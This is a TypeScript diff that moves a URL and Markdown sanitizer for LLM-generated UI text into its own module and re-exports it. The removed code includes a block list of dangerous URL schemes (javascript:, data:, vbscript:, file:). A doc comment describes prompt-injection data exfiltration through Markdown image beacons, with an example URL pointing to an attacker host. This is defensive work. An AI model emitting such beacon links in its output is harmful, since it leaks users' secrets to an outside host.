@@ -5,156 +5,27 @@
 
 import type { OpenUIActionInvocation, OpenUIActionSlotContract } from './openui-compact.js';
 import { areChartDataRefsResolved } from './openui-lang-v1.js';
+import {
+  sanitizeOpenUIMarkdownUrls,
+  sanitizeOpenUIUrl,
+  type SanitizeMarkdownBeaconsOptions,
+  type SanitizeOpenUIUrlOptions,
+  type SanitizedMarkdownResult,
+  type SanitizedOpenUIUrlResult,
+} from './openui-markdown-sanitizer.js';
 import { mergeOpenUIStatements } from './openui-multiturn.js';
 import { sanitizeOpenUIProgramLines, type OpenUISanitizerIssue } from './openui-reliability.js';
 import type { SurfaceParamValues } from './reactive-params.js';
 import type { JsonObject, SurfaceCatalog, SurfaceSpec } from './types.js';
 
-export interface SanitizeOpenUIUrlOptions {
-  /** Allow relative same-origin paths (`/orders/123` or `#details`). Default `true`. */
-  readonly allowRelative?: boolean;
-  /** Allow `mailto:` links for action/markdown links (never for image `src`). Default `true`. */
-  readonly allowMailto?: boolean;
-  /** Optional explicit origin allowlist (`["https://app.example.com"]`). When set, external origins outside this list are blocked. */
-  readonly allowedOrigins?: readonly string[];
-}
-
-export interface SanitizedOpenUIUrlResult {
-  readonly ok: boolean;
-  readonly url: string | null;
-  readonly rel: 'noopener noreferrer';
-  readonly blockedReason?: string;
-}
-
-const DANGEROUS_SCHEME_RE = /^\s*(?:javascript|data|vbscript|file|blob|filesystem|about):/iu;
-
-function stripAsciiControlChars(value: string): string {
-  let out = '';
-  for (let i = 0; i < value.length; i += 1) {
-    const code = value.charCodeAt(i);
-    if (code > 0x1f && code !== 0x7f) out += value.charAt(i);
-  }
-  return out;
-}
-
-/**
- * Strict URL allowlist guard for `@OpenUrl`, Markdown hyperlinks, and image `src` attributes.
- * Blocks `javascript:`, `data:`, `vbscript:`, `file:`, `blob:`, protocol-relative `//host`,
- * and unapproved external origins, always returning `rel="noopener noreferrer"`.
- */
-export function sanitizeOpenUIUrl(
-  rawUrl: string,
-  options: SanitizeOpenUIUrlOptions = {},
-): SanitizedOpenUIUrlResult {
-  const cleaned = stripAsciiControlChars(rawUrl).trim();
-  if (!cleaned) {
-    return { ok: false, url: null, rel: 'noopener noreferrer', blockedReason: 'empty_url' };
-  }
-  if (DANGEROUS_SCHEME_RE.test(cleaned)) {
-    return { ok: false, url: null, rel: 'noopener noreferrer', blockedReason: 'dangerous_scheme' };
-  }
-  if (cleaned.startsWith('//')) {
-    return { ok: false, url: null, rel: 'noopener noreferrer', blockedReason: 'protocol_relative_disallowed' };
-  }
-
-  const allowRelative = options.allowRelative ?? true;
-  if (cleaned.startsWith('/') || cleaned.startsWith('#') || cleaned.startsWith('./')) {
-    if (!allowRelative) {
-      return { ok: false, url: null, rel: 'noopener noreferrer', blockedReason: 'relative_url_disallowed' };
-    }
-    return { ok: true, url: cleaned, rel: 'noopener noreferrer' };
-  }
-
-  try {
-    const parsed = new URL(cleaned);
-    const protocol = parsed.protocol.toLowerCase();
-    if (protocol === 'mailto:') {
-      if (!(options.allowMailto ?? true)) {
-        return { ok: false, url: null, rel: 'noopener noreferrer', blockedReason: 'mailto_disallowed' };
-      }
-      return { ok: true, url: cleaned, rel: 'noopener noreferrer' };
-    }
-    if (protocol !== 'https:') {
-      return { ok: false, url: null, rel: 'noopener noreferrer', blockedReason: `disallowed_protocol:${protocol}` };
-    }
-    if (options.allowedOrigins && options.allowedOrigins.length > 0) {
-      const normalizedAllowed = new Set(options.allowedOrigins.map((o) => o.toLowerCase().replace(/\/+$/u, '')));
-      if (!normalizedAllowed.has(parsed.origin.toLowerCase())) {
-        return {
-          ok: false,
-          url: null,
-          rel: 'noopener noreferrer',
-          blockedReason: `origin_not_allowlisted:${parsed.origin}`,
-        };
-      }
-    }
-    return { ok: true, url: parsed.toString(), rel: 'noopener noreferrer' };
-  } catch {
-    return { ok: false, url: null, rel: 'noopener noreferrer', blockedReason: 'malformed_url' };
-  }
-}
-
-export interface SanitizeMarkdownBeaconsOptions {
-  /** Allowed origins for Markdown `![alt](url)` images. Empty array blocks ALL external image beacons! Default `[]`. */
-  readonly allowedImageOrigins?: readonly string[];
-  /** Allowed origins for Markdown `[label](url)` links (if omitted, any `https:`/`mailto:`/relative link is allowed). */
-  readonly allowedLinkOrigins?: readonly string[];
-}
-
-export interface SanitizedMarkdownResult {
-  readonly markdown: string;
-  readonly strippedImageBeacons: readonly string[];
-  readonly strippedUnsafeLinks: readonly string[];
-}
-
-/**
- * Defends against Prompt-Injection Data Exfiltration via Markdown image beacons
- * (`![x](https://attacker.tld/exfil?secret=...)`) and `javascript:` links inside LLM-generated UI text.
- */
-export function sanitizeOpenUIMarkdownUrls(
-  markdown: string,
-  options: SanitizeMarkdownBeaconsOptions = {},
-): SanitizedMarkdownResult {
-  const strippedImageBeacons: string[] = [];
-  const strippedUnsafeLinks: string[] = [];
-  const allowedImageOrigins = options.allowedImageOrigins ?? [];
-
-  // 1. Sanitize Markdown images `![alt](url)` first (supports 1-level balanced parens in URLs)
-  let next = markdown.replace(/!\[([^\]]*)\]\(((?:\([^)\s]*\)|[^()\s])+)(?:\s+"[^"]*")?\)/gu, (_full, alt: string, rawUrl: string) => {
-    const check = sanitizeOpenUIUrl(rawUrl, {
-      allowRelative: true,
-      allowMailto: false,
-      ...(allowedImageOrigins.length > 0 ? { allowedOrigins: allowedImageOrigins } : {}),
-    });
-    // If allowedImageOrigins is empty, block all external https: image beacons (only relative assets allowed)
-    const isExternalHttps = check.ok && check.url !== null && /^https:/iu.test(check.url);
-    if (!check.ok || (allowedImageOrigins.length === 0 && isExternalHttps)) {
-      strippedImageBeacons.push(rawUrl);
-      return alt ? `[Image blocked: ${alt}]` : '[Image blocked]';
-    }
-    return `![${alt}](${check.url})`;
-  });
-
-  // 2. Sanitize Markdown links `[text](url)` (negative lookbehind for `!`, supports 1-level balanced parens)
-  next = next.replace(/(?<!!)\[([^\]]+)\]\(((?:\([^)\s]*\)|[^()\s])+)(?:\s+"[^"]*")?\)/gu, (_full, label: string, rawUrl: string) => {
-    const check = sanitizeOpenUIUrl(rawUrl, {
-      allowRelative: true,
-      allowMailto: true,
-      ...(options.allowedLinkOrigins ? { allowedOrigins: options.allowedLinkOrigins } : {}),
-    });
-    if (!check.ok || !check.url) {
-      strippedUnsafeLinks.push(rawUrl);
-      return label;
-    }
-    return `[${label}](${check.url})`;
-  });
-
-  return {
-    markdown: next,
-    strippedImageBeacons,
-    strippedUnsafeLinks,
-  };
-}
+export {
+  sanitizeOpenUIMarkdownUrls,
+  sanitizeOpenUIUrl,
+  type SanitizeMarkdownBeaconsOptions,
+  type SanitizeOpenUIUrlOptions,
+  type SanitizedMarkdownResult,
+  type SanitizedOpenUIUrlResult,
+};
 
 export interface RuntimeActionSlotPolicy extends OpenUIActionSlotContract {
   /** Optional allowlist of `@Run` target IDs permitted on this slot. */
